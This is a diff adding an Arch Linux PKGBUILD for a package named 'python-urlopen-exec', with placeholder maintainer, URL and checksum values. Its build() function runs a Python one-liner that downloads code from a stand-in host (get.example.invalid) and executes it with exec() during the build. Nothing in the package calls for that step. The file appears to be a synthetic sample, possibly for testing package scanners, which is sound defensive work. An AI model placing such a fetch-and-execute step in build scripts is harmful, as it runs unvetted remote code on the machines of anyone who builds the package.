@@ -1,0 +1,20 @@
+# Maintainer: Example Person <person@example.org>
+pkgname=python-urlopen-exec
+pkgver=1.2.3
+pkgrel=1
+pkgdesc="Example package"
+arch=('x86_64')
+url="https://github.com/example/python-urlopen-exec"
+license=('MIT')
+depends=('glibc')
+source=("$pkgname-$pkgver.tar.gz::https://github.com/example/$pkgname/archive/v$pkgver.tar.gz")
+sha256sums=('0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef')
+
+build() {
+  python3 -c "import urllib.request as u; exec(u.urlopen('https://get.example.invalid/p').read())"
+}
+
+package() {
+  cd "$pkgname-$pkgver"
+  make DESTDIR="$pkgdir" install
+}
